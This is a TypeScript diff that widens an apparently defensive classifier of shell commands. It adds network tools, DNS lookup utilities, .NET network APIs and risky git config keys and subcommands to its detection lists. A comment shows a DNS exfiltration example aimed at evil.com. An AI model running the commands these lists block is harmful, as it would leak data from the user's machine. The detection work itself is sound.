@@ -56,12 +56,12 @@ const toShare = (text: string) => [text, plainOf(text)].some(view => SHARE.test(
 // HTTP clients: a call that sends data (or has a word the shell fills in) is a sink; any call is a source (it downloads).
 const HTTP_PROGRAMS = ['curl', 'wget', 'wget2', 'invoke-webrequest', 'iwr', 'invoke-restmethod', 'irm', 'http', 'https', 'xh', 'xhs', 'httpie', 'curlie', 'aria2c']
 // Raw sockets and mail: any call sends.
-const RAW = bin('nc|ncat|netcat|socat|telnet|ftp|tftp|smbclient|send-mailmessage|sendmail|mail|mailx|s-nail|msmtp|mutt|swaks|whois|sshfs|websocat|ngrok|cloudflared|invoke-command|icm|enter-pssession|etsn|new-pssession|nsn|invoke-cimmethod|new-cimsession|winrs|invoke-wmimethod|iwmi')
+const RAW = bin('nc|ncat|netcat|socat|telnet|ftp|tftp|smbclient|send-mailmessage|sendmail|mail|mailx|s-nail|msmtp|mutt|swaks|whois|sshfs|websocat|ngrok|cloudflared|invoke-command|icm|enter-pssession|etsn|new-pssession|nsn|invoke-cimmethod|new-cimsession|winrs|invoke-wmimethod|iwmi|imap-send')
 // Remote shells and copies (ssh, sftp, scp, rsync): they send to the host they name (rsync only when it names one).
 // ssh's flags that take a value, so the host is the first word after them.
 const SSH_VALUE = /^-[BbcDEeFIiJLlmOoPpQRSWw]$/
 // Name lookups: a name the shell builds (nslookup $(cat x).evil.com) is DNS exfiltration.
-const LOOKUP = bin('nslookup|dig|host|drill|kdig|resolve-dnsname|getent|ping|test-connection|test-netconnection|tnc|traceroute|tracert')
+const LOOKUP = bin('nslookup|dig|host|drill|kdig|resolve-dnsname|getent|ping|test-connection|test-netconnection|tnc|traceroute|tracert|pathping|nltest|get-wmiobject|gwmi|get-ciminstance|gcim')
 // Programs that open a URL they are handed (a browser, the OS's opener, Windows' downloaders): one the shell fills in carries data.
 const OPENER = bin('start-process|saps|start|xdg-open|open|explorer|rundll32|lynx|w3m|links|elinks|certutil|bitsadmin|firefox|chrome|google-chrome|chromium|msedge|brave|safari')
 // Code the shell builds and then runs (eval "$(... | base64 -d)", iex (...decoded...)): nothing in it can be read.
@@ -91,7 +91,7 @@ const CLOUD: [RegExp, RegExp][] = [
 const INTERPRETER = bin('python[\\d.]*|pythonw|py|node|ts-node|tsx|deno|bun|ruby|perl|php|pwsh|powershell|osascript|lua|rscript')
 const NET_API =
   /(requests\.|urlopen|urllib|http\.client|httpx|aiohttp|socket|fetch\s*\(|['"]https?['"]|['"](node:)?(net|dgram|dns|tls|http2)['"]|https?\.(request|get)|XMLHttpRequest|axios|smtplib|ftplib|Net::HTTP|LWP::|IO::Socket|curl_exec|fsockopen|child_process|subprocess|os\.(system|popen|exec)|\bspawn|\bexec\w*\s*\(|\bsystem\s*\(|`)/i
-const DOTNET_API = /\b(WebClient|Upload(String|File|Data)|HttpClient|Net\.Sockets|TcpClient|UdpClient|SmtpClient|WebRequest\]::Create|Net\.Dns\b|Dns\]::|Process\]::Start|ComObject|XMLHTTP|WinHttp|InternetExplorer\.Application|WebSockets|ClientWebSocket|NetworkInformation\.Ping|Ping\]::new)/i
+const DOTNET_API = /\b(WebClient|Upload(String|File|Data)|HttpClient|Net\.Sockets|TcpClient|UdpClient|SmtpClient|WebRequest\]::Create|Net\.Dns\b|Dns\]::|Process\]::Start|ComObject|XMLHTTP|WinHttp|InternetExplorer\.Application|WebSockets|ClientWebSocket|NetworkInformation\.Ping|Ping\]::new|GetTypeFromProgID|GetTypeFromCLSID|DOMDocument|ServerXMLHTTP)/i
 // Inline code read for its own words: a URL, code it builds and runs (eval of base64), or a language's own URL reader.
 const NET_CODE =
   /(:\/\/|\beval\b|__import__|importlib\.import_module|\bFunction\s*\(|\bimport\s*\(|\brequire\s*\([^)]*\+|\bfrom\s+(http|urllib|socket|ftplib|smtplib)\b|\bimport\s+(http|urllib|socket)\b|do shell script|file_get_contents|\bfopen\s*\(|open-uri|download\.file)/i
@@ -216,7 +216,7 @@ const httpSink = (program: string, args: string[]): Sink | undefined => {
 // git config keys that send elsewhere or run a program: a remote's URL, a URL rewrite, an alias (! runs a shell), ssh, hooks,
 // a credential helper, receive-pack.
 // push.* and submodule.* make a push recurse into a submodule's own remote.
-const GIT_RISKY_KEY = /^(remote\.|branch\.|url\.|alias\.|push\.|submodule\.|core\.(sshcommand|hookspath|gitproxy|askpass|fsmonitor|editor|pager)|sequence\.editor|filter\.|diff\.|merge\.|gpg\.|pager\.|interactive\.difffilter|trailer\.|difftool\.|mergetool\.|core\.alternaterefs|sendemail\.|browser\.|web\.browser|credential\.|.*\.(receivepack|uploadpack)$|include|http\.(proxy|.*\.proxy))/i
+const GIT_RISKY_KEY = /^(remote\.|branch\.|url\.|alias\.|push\.|submodule\.|core\.(sshcommand|hookspath|gitproxy|askpass|fsmonitor|editor|pager)|sequence\.editor|filter\.|diff\.|merge\.|gpg\.|pager\.|interactive\.difffilter|trailer\.|difftool\.|mergetool\.|core\.alternaterefs|sendemail\.|browser\.|web\.browser|credential\.|.*\.(receivepack|uploadpack)$|include|http\.|imap\.|tar\.|man\.|instaweb\.)/i
 
 const gitSinks = (args: string[]): Sink[] => {
   let at = 0
@@ -245,11 +245,12 @@ const gitSinks = (args: string[]): Sink[] => {
     return [{ what: `git remote ${rest[0]}` }]
   }
 
-  if (sub === 'config' && !rest.some(arg => /^(--get|--get-all|--get-regexp|--get-urlmatch|--list|-l|--show-origin|--show-scope|get|list)$/.test(arg)) && rest.some(arg => GIT_RISKY_KEY.test(arg.replace(/^--(add|replace-all|unset|unset-all)$/, '')) || isFilled(arg))) {
+  // git config's read mode: a --get/--list flag, or get/list as the first word (git config get x); in git config k v get, get is a value.
+  if (sub === 'config' && !rest.some(arg => /^(--get|--get-all|--get-regexp|--get-urlmatch|--list|-l|--show-origin|--show-scope)$/.test(arg)) && !/^(get|list)$/.test(nonFlags(rest)[0] ?? '') && rest.some(arg => GIT_RISKY_KEY.test(arg.replace(/^--(add|replace-all|unset|unset-all)$/, '')) || isFilled(arg))) {
     return [{ what: 'git config of a remote, URL rewrite, alias, hook or helper' }]
   }
 
-  if (sub === 'send-email' || sub === 'send-pack' || sub === 'http-push' || (sub === 'lfs' && /^(push|pre-push)$/.test(nonFlags(rest)[0] ?? '')) || (sub === 'svn' && /^(dcommit|commit-diff|set-tree|branch|tag)$/.test(nonFlags(rest)[0] ?? '')) || (sub === 'p4' && /^submit$/.test(nonFlags(rest)[0] ?? ''))) {
+  if (sub === 'send-email' || sub === 'send-pack' || sub === 'http-push' || sub === 'imap-send' || sub === 'cvsexportcommit' || (sub === 'lfs' && /^(push|pre-push)$/.test(nonFlags(rest)[0] ?? '')) || (sub === 'svn' && /^(dcommit|commit-diff|set-tree|branch|tag)$/.test(nonFlags(rest)[0] ?? '')) || (sub === 'p4' && /^submit$/.test(nonFlags(rest)[0] ?? ''))) {
     return [{ what: `git ${sub}` }]
   }
 
